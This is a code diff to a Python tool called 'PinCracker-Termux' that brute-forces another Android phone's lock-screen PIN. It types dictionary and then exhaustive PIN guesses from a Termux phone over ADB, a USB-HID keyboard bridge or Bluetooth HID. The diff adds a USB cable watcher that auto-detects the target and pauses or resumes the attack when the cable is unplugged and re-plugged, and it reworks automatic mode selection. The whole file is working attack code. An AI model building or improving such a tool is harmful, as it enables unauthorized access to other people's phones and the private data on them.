@@ -24,23 +24,33 @@ import time
 from dataclasses import dataclass, field
 from datetime import datetime, timezone
 from pathlib import Path
-from typing import Any, Iterable, Optional
+from typing import Any, Callable, Iterable, Optional
 
 # ===== CONFIG =====
 
 APP_NAME = "PinCracker-Termux"
-VERSION = "3.0.0"
+VERSION = "3.1.0"
 LENGTHS = (4, 6, 8)
 MODES = ("auto", "adb", "ble-hid", "usb-hid", "manual")
 
-STATE_DIR = Path("state")
-LOGS_DIR = Path("logs")
+# Paths are anchored to this file, so `python pincracker.py` works from any cwd.
+BASE_DIR = Path(__file__).resolve().parent
+STATE_DIR = BASE_DIR / "state"
+LOGS_DIR = BASE_DIR / "logs"
 STATE_FILE = STATE_DIR / "session.json"
 LOG_FILE = LOGS_DIR / "attempts.jsonl"
 DRY_LOG_FILE = LOGS_DIR / "dry-run.jsonl"
 
+# Cable watcher (auto-detect on plug-in).
+WATCH_INTERVAL = 1.0          # seconds between polls (also the debounce unit)
+WAIT_FOR_CABLE = 30.0         # startup: wait this long for a cable before manual
+PROBE_TIMEOUT = 3.0           # timeout for each external probe command
+SYSFS_USB = Path("/sys/bus/usb/devices")
+USB_NODE_RE = re.compile(r"^\d+-[\d.]+$")   # device nodes, not root hubs/interfaces
+
 DEFAULT_DELAY = 1.2
 DEFAULT_STRATEGY = "full"
+DEFAULT_LENGTH = 4
 ADB_TIMEOUT = 8.0
 ADB_RETRIES = 3
 ADB_BACKOFF = 1.0
@@ -61,6 +71,7 @@ HID_DIGITS = {"0": 0x27, "1": 0x1E, "2": 0x1F, "3": 0x20, "4": 0x21,
 HID_ENTER = 0x28
 HID_BACKSPACE = 0x2A
 LOCKOUT_WARN_EVERY = 5
+CABLE_MODES = ("adb", "usb-hid")  # modes whose channel is the physical cable
 
 # Category justification (why humans actually choose these PINs):
 #   repeated       - minimum memory load ("0000", "121212", "11111111")
@@ -863,8 +874,153 @@ class DryRunTransport(Transport):
         return "FAILURE", "simulated miss"
 
 
+def _read_sysfs(path: Path) -> str:
+    """Return a stripped sysfs attribute, or ``?`` when unreadable."""
+    try:
+        return path.read_text(encoding="utf-8").strip() or "?"
+    except OSError:
+        return "?"
+
+
+class UsbWatcher:
+    """Debounced USB attach/detach detector built from three probes.
+
+    Every poll asks, in order: ``termux-usb -l`` (Android USB Host API),
+    ``adb devices`` (ADB-eligible phones) and ``/sys/bus/usb/devices`` (raw
+    kernel view). The union of their answers is the device signature. A new
+    signature must be seen on two consecutive polls before it is committed,
+    so a single physical plug-in produces exactly one ``attach`` event.
+    """
+
+    def __init__(self, interval: float = WATCH_INTERVAL, adb_path: str = "adb") -> None:
+        self.interval = max(0.2, float(interval))
+        self.adb_path = adb_path
+        self.probes: list[Callable[[], set[str]]] = [
+            self._probe_termux_usb, self._probe_adb, self._probe_sysfs,
+        ]
+        self.current: frozenset[str] = frozenset()
+        self._candidate: Optional[frozenset[str]] = None
+
+    def _probe_termux_usb(self) -> set[str]:
+        if shutil.which("termux-usb") is None:
+            return set()
+        try:
+            proc = subprocess.run(["termux-usb", "-l"], capture_output=True, text=True,
+                                  timeout=PROBE_TIMEOUT, check=False)
+            items = json.loads(proc.stdout or "[]")
+        except (OSError, subprocess.SubprocessError, ValueError):
+            return set()
+        if not isinstance(items, list):
+            return set()
+        return {f"termux:{item}" for item in items if isinstance(item, str)}
+
+    def _probe_adb(self) -> set[str]:
+        if shutil.which(self.adb_path) is None:
+            return set()
+        try:
+            proc = subprocess.run([self.adb_path, "devices"], capture_output=True,
+                                  text=True, timeout=PROBE_TIMEOUT, check=False)
+        except (OSError, subprocess.SubprocessError):
+            return set()
+        found: set[str] = set()
+        for line in proc.stdout.splitlines()[1:]:
+            parts = line.split()
+            if len(parts) >= 2:
+                found.add(f"adb:{parts[0]}:{parts[1]}")
+        return found
+
+    def _probe_sysfs(self) -> set[str]:
+        try:
+            nodes = list(SYSFS_USB.iterdir())
+        except OSError:
+            return set()
+        found: set[str] = set()
+        for node in nodes:
+            if USB_NODE_RE.match(node.name):
+                vid = _read_sysfs(node / "idVendor")
+                pid = _read_sysfs(node / "idProduct")
+                found.add(f"sys:{node.name}:{vid}:{pid}")
+        return found
+
+    def snapshot(self) -> frozenset[str]:
+        """Return the raw union of all probes, without debouncing."""
+        seen: set[str] = set()
+        for probe in self.probes:
+            try:
+                seen |= probe()
+            except Exception:  # a broken probe must never stop the watcher
+                continue
+        return frozenset(seen)
+
+    def present_now(self) -> bool:
+        """Return True if any cable-side device is visible right now."""
+        return bool(self.snapshot())
+
+    def tick(self) -> Optional[str]:
+        """Poll once; return ``attach``/``detach`` only when a change is confirmed."""
+        seen = self.snapshot()
+        if seen == self.current:
+            self._candidate = None
+            return None
+        if seen != self._candidate:
+            self._candidate = seen  # first sighting: confirm on the next poll
+            return None
+        previous, self.current = self.current, seen
+        self._candidate = None
+        return "attach" if seen - previous else "detach"
+
+    def wait_for_attach(self, timeout: float) -> bool:
+        """Poll until a debounced attach event or until ``timeout`` elapses."""
+        deadline = time.monotonic() + timeout
+        while time.monotonic() < deadline:
+            if self.tick() == "attach":
+                return True
+            time.sleep(self.interval)
+        return False
+
+    def wait_until_present(self) -> None:
+        """Block until a device is seen on two consecutive polls."""
+        streak = 0
+        while True:
+            seen = self.snapshot()
+            streak = streak + 1 if seen else 0
+            if streak >= 2:
+                self.current = seen
+                self._candidate = None
+                return
+            time.sleep(self.interval)
+
+    def report(self) -> list[tuple[str, bool, str]]:
+        """Return ``(name, available, note)`` for each probe, for --diagnose."""
+        rows = [
+            ("termux-usb", shutil.which("termux-usb") is not None,
+             "Termux:API installed" if shutil.which("termux-usb")
+             else "missing — pkg install termux-api + Termux:API app"),
+            ("adb devices", shutil.which(self.adb_path) is not None,
+             "adb on PATH" if shutil.which(self.adb_path) else "adb not found"),
+            ("sysfs usb", SYSFS_USB.is_dir() and os.access(SYSFS_USB, os.R_OK),
+             "readable" if SYSFS_USB.is_dir() and os.access(SYSFS_USB, os.R_OK)
+             else "not readable on this device (SELinux)"),
+        ]
+        return rows
+
+
+def describe_device(item: str) -> str:
+    """Turn a watcher device id into a short human-readable label."""
+    kind, _, rest = item.partition(":")
+    if kind == "termux":
+        return f"USB {rest}"
+    if kind == "adb":
+        serial, _, state = rest.rpartition(":")
+        return f"ADB {serial} ({state})"
+    if kind == "sys":
+        port, _, ids = rest.partition(":")
+        return f"USB {ids} on port {port}"
+    return item
+
+
 def detect_modes(args: argparse.Namespace, ui: BaseUI) -> list[Probe]:
-    """Probe ADB, USB serial HID, and Bluetooth HID; return sorted results."""
+    """Probe ADB, USB serial HID, Bluetooth HID and manual; return sorted results."""
     transports: list[Transport] = [
         AdbTransport(adb_path=args.adb_path, serial=args.adb_serial,
                      no_swipe=args.no_swipe, submit_key=args.submit_key),
@@ -882,6 +1038,31 @@ def recommend_mode(probes: list[Probe]) -> str:
         if probe.ok:
             return probe.mode
     return "manual"
+
+
+def decide_mode(probes: list[Probe], devices: frozenset[str]) -> tuple[str, str]:
+    """Auto-select the best mode and return ``(mode, reason)``.
+
+    Order: ADB (full automation) > USB-HID bridge (zero target config) >
+    Bluetooth HID (only when no cable path is ready) > manual.
+    """
+    by_mode = {p.mode: p for p in probes}
+    adb_p, hid_p, ble_p = by_mode["adb"], by_mode["usb-hid"], by_mode["ble-hid"]
+    if adb_p.ok:
+        return "adb", f"ADB is authorized ({adb_p.detail}); full automation via adb shell input."
+    if hid_p.ok:
+        return "usb-hid", (f"HID bridge answered PONG ({hid_p.detail}). The target needs no "
+                           "settings because Android accepts keyboard input on the lock screen.")
+    if ble_p.ok:
+        return "ble-hid", (f"No cable path is ready (ADB: {adb_p.detail}; HID bridge: "
+                           f"{hid_p.detail}); using Bluetooth HID.")
+    if devices:
+        why = (f"cable device(s) found but no ADB and no HID bridge (ADB: {adb_p.detail}; "
+               f"HID bridge: {hid_p.detail}).")
+    else:
+        why = "no cable or Bluetooth device found."
+    return "manual", f"{why} Using the manual candidate list."
+
 
 
 # ===== ENGINE =====
@@ -953,13 +1134,45 @@ def log_attempt(path: Path, record: dict[str, Any]) -> None:
         handle.flush()
 
 
+def wait_for_reconnect(ui: BaseUI, watcher: UsbWatcher, session: Session,
+                       state_path: Path,
+                       reconnect: Callable[[], Optional[Transport]]) -> Transport:
+    """Pause safely on cable loss, then resume on re-plug without user input.
+
+    Progress is saved first. Returns a freshly prepared transport once the
+    cable is stable again and the target channel answers.
+    """
+    session.save(state_path)
+    ui.panel("CABLE DISCONNECTED", [
+        f"Paused after {session.attempts} attempts. Progress is saved.",
+        "Re-plug the OTG cable and the search resumes by itself.",
+        "Press Ctrl+C to quit.",
+    ], "warn")
+    reported = False
+    while True:
+        watcher.wait_until_present()
+        transport = reconnect()
+        if transport is not None:
+            ui.say("Cable detected again — resuming from the saved position.", "success")
+            return transport
+        if not reported:
+            ui.say("Cable is back but the target channel is not ready yet; retrying...",
+                   "warn")
+            reported = True
+        time.sleep(watcher.interval)
+
+
 def run_search(ui: BaseUI, transport: Transport, session: Session,
-               args: argparse.Namespace, state_path: Path,
-               log_path: Path) -> tuple[bool, Optional[str], int]:
+               args: argparse.Namespace, state_path: Path, log_path: Path,
+               watcher: Optional[UsbWatcher] = None,
+               reconnect: Optional[Callable[[], Optional[Transport]]] = None,
+               ) -> tuple[bool, Optional[str], int]:
     """Execute dictionary then exhaustive phases, checkpointing every attempt.
 
-    Returns ``(found, pin, attempts_this_run)`` and raises KeyboardInterrupt
-    after saving state so Ctrl+C never loses progress.
+    When ``watcher`` and ``reconnect`` are given, a cable loss pauses the run
+    (state saved) and a re-plug resumes it with a freshly selected transport.
+    Returns ``(found, pin, attempts_this_run)``; Ctrl+C saves state and raises
+    KeyboardInterrupt. The transport that is active at exit is always closed.
     """
     dictionary = dictionary_pins(session.pin_length)
     dict_set = set(dictionary)
@@ -967,7 +1180,6 @@ def run_search(ui: BaseUI, transport: Transport, session: Session,
     total = len(dictionary) + exhaustive_total
     start_attempts = session.attempts
     ema = max(0.05, session.delay + 0.4)
-    blind = not transport.can_detect_success and not transport.interactive
     errors = 0
 
     ui.progress_start(total, session.attempts, "Phase A · dictionary")
@@ -996,10 +1208,24 @@ def run_search(ui: BaseUI, transport: Transport, session: Session,
             if args.max_attempts and session.attempts - start_attempts >= args.max_attempts:
                 break
 
+            watching = (watcher is not None and reconnect is not None
+                        and transport.mode in CABLE_MODES)
+            if watching and not watcher.present_now():
+                transport.close()
+                transport = wait_for_reconnect(ui, watcher, session, state_path, reconnect)
+                errors = 0
+                continue
+
             cycle = time.monotonic()
             outcome, detail = transport.send_pin(pin)
 
             if outcome == "ERROR":
+                if watching and not watcher.present_now():
+                    transport.close()
+                    transport = wait_for_reconnect(ui, watcher, session, state_path,
+                                                   reconnect)
+                    errors = 0
+                    continue
                 errors += 1
                 ui.say(f"Transport error: {detail}", "warn")
                 if errors >= ADB_RETRIES:
@@ -1011,7 +1237,8 @@ def run_search(ui: BaseUI, transport: Transport, session: Session,
                 continue
             errors = 0
 
-            if blind and outcome == "FAILURE":
+            if not transport.can_detect_success and not transport.interactive \
+                    and outcome == "FAILURE":
                 answer = ui.ask(f"  Did {pin} unlock the phone? [y/N] ", "n")
                 if answer.strip().lower().startswith("y"):
                     outcome, detail = "SUCCESS", "operator confirmed"
@@ -1054,6 +1281,7 @@ def run_search(ui: BaseUI, transport: Transport, session: Session,
         raise
     finally:
         ui.progress_stop()
+        transport.close()
 
     return False, None, session.attempts - start_attempts
 
@@ -1074,7 +1302,7 @@ def build_parser() -> argparse.ArgumentParser:
     parser.add_argument("--diagnose", action="store_true",
                         help="Probe ADB / Bluetooth / serial and print a table, then exit.")
     parser.add_argument("--length", type=int, choices=LENGTHS, default=None,
-                        help="Target PIN length (asks in wizard if no saved session).")
+                        help="Target PIN length; skips the length question.")
     parser.add_argument("--delay", type=float, default=None,
                         help="Seconds between attempts.")
     parser.add_argument("--strategy", choices=("full", "dictionary"), default=None,
@@ -1082,9 +1310,9 @@ def build_parser() -> argparse.ArgumentParser:
     parser.add_argument("--max-attempts", type=int, default=None,
                         help="Stop after this many attempts in this run.")
     parser.add_argument("--fresh", action="store_true",
-                        help="Ignore the saved session and run the wizard again.")
+                        help="Ignore the saved session and ask for the PIN length again.")
     parser.add_argument("--wizard", action="store_true",
-                        help="Show the first-run wizard even if a session exists.")
+                        help="Ask the PIN length again even if a session exists.")
     parser.add_argument("--dry-run", action="store_true",
                         help="Simulate a full run with no hardware.")
     parser.add_argument("--dry-run-pin", default=None,
@@ -1103,6 +1331,10 @@ def build_parser() -> argparse.ArgumentParser:
                         help="Bluetooth address for ble-hid mode.")
     parser.add_argument("--bt-classic", action="store_true",
                         help="Use Classic L2CAP HID instead of BLE GATT.")
+    parser.add_argument("--watch-interval", type=float, default=WATCH_INTERVAL,
+                        help="Seconds between cable polls (debounced).")
+    parser.add_argument("--no-watch", action="store_true",
+                        help="Disable the cable watcher: no auto-pause or auto-resume.")
     parser.add_argument("--version", action="version", version=f"{APP_NAME} {VERSION}")
     return parser
 
@@ -1124,43 +1356,6 @@ def ask_int(ui: BaseUI, prompt: str, default: int, choices: Iterable[int]) -> in
         ui.say(f"Please choose one of: {', '.join(str(v) for v in valid)}", "warn")
 
 
-def ask_float(ui: BaseUI, prompt: str, default: float, minimum: float = 0.0) -> float:
-    """Ask for a non-negative float with a guaranteed-safe default."""
-    while True:
-        answer = ui.ask(prompt, str(default)).strip()
-        if not answer:
-            return default
-        try:
-            value = float(answer)
-        except ValueError:
-            ui.say("Please enter a number, or press ENTER for the default.", "warn")
-            continue
-        if value >= minimum:
-            return value
-        ui.say(f"Please enter a value >= {minimum}.", "warn")
-
-
-def run_wizard(ui: BaseUI, recommended: str) -> Session:
-    """First-run setup: ENTER through every question gives a working config."""
-    ui.panel("FIRST-RUN SETUP", [
-        "Press ENTER at any question to accept the default.",
-        "You can change any of these later with CLI flags.",
-    ], "warn")
-    length = ask_int(ui, "Target PIN length (4/6/8) [4]: ", 4, LENGTHS)
-    strategy = ui.ask("Search strategy: full=dictionary+exhaustive, "
-                      "dictionary=common only [full]: ", DEFAULT_STRATEGY).strip().lower()
-    if strategy not in ("full", "dictionary"):
-        strategy = DEFAULT_STRATEGY
-    delay = ask_float(ui, "Delay between attempts in seconds [1.2]: ", DEFAULT_DELAY)
-    mode = ui.ask(f"Operating mode [auto -> {recommended}]: ", "auto").strip().lower()
-    if mode not in MODES:
-        mode = "auto"
-    session = Session(pin_length=length, strategy=strategy, delay=delay, mode=mode)
-    session.save()
-    ui.say(f"Setup saved to {STATE_FILE}.", "success")
-    return session
-
-
 def select_transport(mode: str, ui: BaseUI, args: argparse.Namespace) -> Transport:
     """Instantiate the chosen transport."""
     if mode == "adb":
@@ -1176,8 +1371,204 @@ def select_transport(mode: str, ui: BaseUI, args: argparse.Namespace) -> Transpo
     raise TransportError(f"Unknown mode: {mode}")
 
 
+@dataclass
+class Choice:
+    """Outcome of one auto-detection cycle."""
+
+    mode: str
+    reason: str
+    probes: list[Probe]
+    devices: frozenset[str]
+    transport: Optional[Transport] = None
+    error: str = ""
+
+
+def choose_transport(args: argparse.Namespace, ui: BaseUI,
+                     watcher: Optional[UsbWatcher], forced: Optional[str],
+                     note: str = "") -> Choice:
+    """Probe every mode, auto-select one, and prepare it. Prints nothing.
+
+    ``note`` explains a forced choice that the tool made itself (for example a
+    startup timeout); otherwise a forced mode is reported as set with --mode.
+    """
+    probes = detect_modes(args, ui)
+    devices = watcher.snapshot() if watcher is not None else frozenset()
+    if forced:
+        mode, reason = forced, note or "forced with --mode"
+    else:
+        mode, reason = decide_mode(probes, devices)
+    choice = Choice(mode, reason, probes, devices)
+    transport = select_transport(mode, ui, args)
+    try:
+        transport.prepare()
+    except TransportError as exc:
+        choice.error = str(exc)
+        transport.close()
+        return choice
+    choice.transport = transport
+    return choice
+
+
+def show_decision(ui: BaseUI, choice: Choice, title: str) -> None:
+    """Render the colored decision panel: devices, chosen mode, and why."""
+    devices = ", ".join(describe_device(d) for d in sorted(choice.devices)) or "none"
+    lines = [f"Cable devices: {devices}", f"Chosen mode:   {choice.mode}",
+             f"Why:           {choice.reason}", ""]
+    lines += [f"{p.mode:<9} {'READY ' if p.ok else 'no    '} {p.detail}"
+              for p in choice.probes]
+    ui.panel(title, lines, "success")
+
+
+def run_dry(args: argparse.Namespace, ui: BaseUI) -> int:
+    """Simulate a full run with no hardware (never touches the real session)."""
+    length = args.length or DEFAULT_LENGTH
+    dictionary = dictionary_pins(length)
+    target = args.dry_run_pin or (dictionary[5] if len(dictionary) > 5
+                                  else pin_at(0, length))
+    session = Session(pin_length=length, strategy=args.strategy or DEFAULT_STRATEGY,
+                      delay=0.0, mode="dry-run")
+    state_path = STATE_DIR / "dry-run.session.json"
+    if state_path.exists():
+        state_path.unlink()
+    ui.say("Dry run: simulated target, no hardware is touched.", "info")
+    return finish_run(ui, DryRunTransport(target), session, args, state_path,
+                      DRY_LOG_FILE, None, None)
+
+
+def finish_run(ui: BaseUI, transport: Transport, session: Session,
+               args: argparse.Namespace, state_path: Path, log_path: Path,
+               watcher: Optional[UsbWatcher],
+               reconnect: Optional[Callable[[], Optional[Transport]]]) -> int:
+    """Run the search and print the summary; return the process exit code."""
+    started = time.monotonic()
+    try:
+        found, pin, count = run_search(ui, transport, session, args, state_path,
+                                       log_path, watcher, reconnect)
+    except KeyboardInterrupt:
+        ui.say(f"Interrupted — progress saved to {state_path}. "
+               "Just run ./run.sh again to resume.", "warn")
+        return 130
+    ui.summary(found, pin, [
+        ("Mode", session.mode),
+        ("PIN length", f"{session.pin_length} digits"),
+        ("Strategy", session.strategy),
+        ("Attempts this run", str(count)),
+        ("Total attempts", str(session.attempts)),
+        ("Elapsed", format_duration(time.monotonic() - started)),
+        ("State", str(state_path)),
+        ("Log", str(log_path)),
+    ])
+    if found:
+        ui.say("Delete ./state and ./logs when done — they contain your PINs.", "success")
+    return 0 if found else 1
+
+
+def run_live(args: argparse.Namespace, ui: BaseUI) -> int:
+    """Real hardware run: watch the cable, auto-select a mode, ask PIN length, search."""
+    existing = None if args.fresh else Session.load()
+    if existing is not None and existing.phase == "done" and existing.found_pin:
+        ui.panel("ALREADY SOLVED", [
+            f"Saved session already found PIN: {existing.found_pin}",
+            "Run with --fresh to start a new search.",
+            "Delete ./state and ./logs when done — they contain your PINs.",
+        ], "success")
+        return 0
+
+    forced = None if args.mode == "auto" else args.mode
+    watcher = UsbWatcher(args.watch_interval, args.adb_path)
+    watch_on = not args.no_watch
+    active_watcher = watcher if watch_on else None
+
+    initial_forced = forced
+    if watch_on and forced is None and not watcher.snapshot():
+        ui.panel("WAITING FOR CABLE", [
+            "Connect the target phone to this phone with the OTG cable.",
+            f"Waiting up to {WAIT_FOR_CABLE:.0f}s, then using manual mode. Ctrl+C quits.",
+        ], "info")
+        if watcher.wait_for_attach(WAIT_FOR_CABLE):
+            ui.say("Cable detected.", "success")
+        else:
+            ui.say(f"No cable after {WAIT_FOR_CABLE:.0f}s — using manual mode.", "warn")
+            initial_forced = "manual"
+    timeout_note = ("no cable arrived during the startup wait; manual candidate list"
+                    if initial_forced == "manual" and forced is None else "")
+
+    choice = choose_transport(args, ui, active_watcher, initial_forced, timeout_note)
+    while choice.transport is None:
+        if not watch_on:
+            ui.panel("CANNOT START MODE", [
+                choice.error,
+                "Try: python pincracker.py --diagnose",
+                "Or force software-only mode: python pincracker.py --mode manual",
+            ], "failure")
+            return 1
+        ui.say(f"{choice.mode} not ready: {choice.error}. Retrying...", "warn")
+        time.sleep(watcher.interval)
+        choice = choose_transport(args, ui, active_watcher, forced, timeout_note)
+    show_decision(ui, choice, "AUTO-DETECT DECISION")
+
+    if existing is None or args.fresh or args.wizard:
+        if args.length is not None:
+            length = args.length
+        else:
+            length = ask_int(ui, "PIN length: 4 / 6 / 8 (default 4): ",
+                             DEFAULT_LENGTH, LENGTHS)
+        session = Session(pin_length=length,
+                          strategy=args.strategy or DEFAULT_STRATEGY,
+                          delay=DEFAULT_DELAY, mode=choice.mode)
+        session.save(STATE_FILE)
+        ui.say(f"Saved to {STATE_FILE}.", "success")
+    else:
+        session = existing
+        ui.say(f"Auto-resuming saved session: {session.phase} at index "
+               f"{session.phase_index} ({session.attempts} attempts logged).", "success")
+
+    # CLI flags always override saved values.
+    if args.length is not None and args.length != session.pin_length:
+        ui.say(f"--length {args.length} overrides saved length {session.pin_length}; "
+               "starting fresh.", "warn")
+        session.pin_length = args.length
+        session.phase = "dictionary"
+        session.phase_index = 0
+    if args.delay is not None:
+        session.delay = max(0.0, args.delay)
+    if args.strategy is not None:
+        session.strategy = args.strategy
+    session.mode = choice.mode
+    session.save(STATE_FILE)
+
+    def reconnect() -> Optional[Transport]:
+        """Re-run detection after a re-plug; return a ready transport or None."""
+        fresh = choose_transport(args, ui, active_watcher, forced)
+        if fresh.transport is None:
+            return None
+        session.mode = fresh.mode
+        session.save(STATE_FILE)
+        show_decision(ui, fresh, "RE-DETECTED")
+        return fresh.transport
+
+    return finish_run(ui, choice.transport, session, args, STATE_FILE, LOG_FILE,
+                      active_watcher, reconnect if watch_on else None)
+
+
+def print_diagnose(args: argparse.Namespace, ui: BaseUI) -> int:
+    """Print the mode table and watcher probe status, then exit."""
+    probes = detect_modes(args, ui)
+    watcher = UsbWatcher(args.watch_interval, args.adb_path)
+    ui.table("WATCHER PROBES", ["PROBE", "STATUS", "NOTE"],
+             [[name, "OK" if ok else "UNAVAILABLE", note]
+              for name, ok, note in watcher.report()])
+    devices = watcher.snapshot()
+    ui.table("MODE DIAGNOSIS", ["MODE", "STATUS", "DETAIL"],
+             [[p.mode, "READY" if p.ok else "OFFLINE", p.detail] for p in probes])
+    ui.say("Cable devices now: " + (", ".join(describe_device(d) for d in sorted(devices))
+                                    or "none"), "info")
+    ui.say(f"Recommended mode: {recommend_mode(probes)}", "mode")
+    return 0
+
+
 def main(argv: Optional[list[str]] = None) -> int:
-    """Entry point: setup, detect, wizard/resume, search, summary."""
+    """Entry point: watch for a cable, auto-select mode, ask PIN length, search."""
     args = build_parser().parse_args(argv)
     STATE_DIR.mkdir(parents=True, exist_ok=True)
     LOGS_DIR.mkdir(parents=True, exist_ok=True)
@@ -1187,111 +1578,15 @@ def main(argv: Optional[list[str]] = None) -> int:
     if not HAS_RICH and not args.plain:
         ui.say("rich is not installed — using plain-text mode (everything still works).",
                "warn")
-
-    probes = detect_modes(args, ui)
-    recommended = recommend_mode(probes)
     if args.diagnose:
-        ui.table("MODE DIAGNOSIS", ["MODE", "STATUS", "DETAIL"],
-                 [[p.mode, "READY" if p.ok else "OFFLINE", p.detail] for p in probes])
-        ui.say(f"Recommended mode: {recommended}", "mode")
-        return 0
-
-    ui.panel("AUTO-DETECTED MODES",
-             [f"{p.mode:<9} {'READY ' if p.ok else 'OFFLINE'}  {p.detail}"
-              for p in probes], "info")
-    ui.say(f"Recommended: {recommended}", "mode")
-
-    if args.dry_run:
-        dictionary = dictionary_pins(args.length or 4)
-        target = args.dry_run_pin or (dictionary[5] if len(dictionary) > 5
-                                      else pin_at(0, args.length or 4))
-        session = Session(
-            pin_length=args.length or 4,
-            strategy=args.strategy or DEFAULT_STRATEGY,
-            delay=0.0,
-            mode="dry-run",
-        )
-        state_path = STATE_DIR / "dry-run.session.json"
-        log_path = DRY_LOG_FILE
-        if state_path.exists():
-            state_path.unlink()
-    else:
-        existing = None if args.fresh else Session.load()
-        if existing is not None and existing.phase == "done" and existing.found_pin:
-            ui.panel("ALREADY SOLVED", [
-                f"Saved session already found PIN: {existing.found_pin}",
-                "Run with --fresh to start a new search.",
-                "Delete ./state and ./logs when done — they contain your PINs.",
-            ], "success")
-            return 0
-        if existing is None or args.wizard or args.fresh:
-            session = run_wizard(ui, recommended)
-        else:
-            session = existing
-            ui.say(f"Auto-resuming saved session: {session.phase} "
-                   f"at index {session.phase_index} "
-                   f"({session.attempts} attempts logged).", "success")
-        state_path = STATE_FILE
-        log_path = LOG_FILE
-
-    # CLI flags always override saved wizard values.
-    if args.length is not None and args.length != session.pin_length:
-        ui.say(f"--length {args.length} overrides saved length "
-               f"{session.pin_length}; starting fresh.", "warn")
-        session.pin_length = args.length
-        session.phase = "dictionary"
-        session.phase_index = 0
-    if args.delay is not None:
-        session.delay = max(0.0, args.delay)
-    if args.strategy is not None:
-        session.strategy = args.strategy
-    if args.dry_run:
-        session.delay = 0.0
-
-    mode = ("dry-run" if args.dry_run else
-            recommended if session.mode == "auto" else session.mode)
-    if args.mode != "auto":
-        mode = args.mode
-    session.mode = mode
-    session.save(state_path)
-
+        return print_diagnose(args, ui)
     try:
-        transport: Transport = (DryRunTransport(target) if args.dry_run
-                                else select_transport(mode, ui, args))
-        transport.prepare()
-    except TransportError as exc:
-        ui.panel("CANNOT START MODE", [
-            str(exc),
-            "Try: python pincracker.py --diagnose",
-            "Or force software-only mode: python pincracker.py --mode manual",
-        ], "failure")
-        return 1
-
-    started = time.monotonic()
-    try:
-        found, pin, count = run_search(ui, transport, session, args,
-                                       state_path, log_path)
-    except KeyboardInterrupt:
-        ui.say(f"Interrupted — progress saved to {state_path}. "
-               "Just run ./run.sh again to resume.", "warn")
+        if args.dry_run:
+            return run_dry(args, ui)
+        return run_live(args, ui)
+    except KeyboardInterrupt:  # Ctrl+C during cable wait, probes, or prompts
+        ui.say("Interrupted — nothing lost. Run ./run.sh again to resume.", "warn")
         return 130
-    finally:
-        transport.close()
-
-    elapsed = format_duration(time.monotonic() - started)
-    ui.summary(found, pin, [
-        ("Mode", mode),
-        ("PIN length", f"{session.pin_length} digits"),
-        ("Strategy", session.strategy),
-        ("Attempts this run", str(count)),
-        ("Total attempts", str(session.attempts)),
-        ("Elapsed", elapsed),
-        ("State", str(state_path)),
-        ("Log", str(log_path)),
-    ])
-    if found:
-        ui.say("Delete ./state and ./logs when done — they contain your PINs.", "success")
-    return 0 if found else 1
 
 
 if __name__ == "__main__":
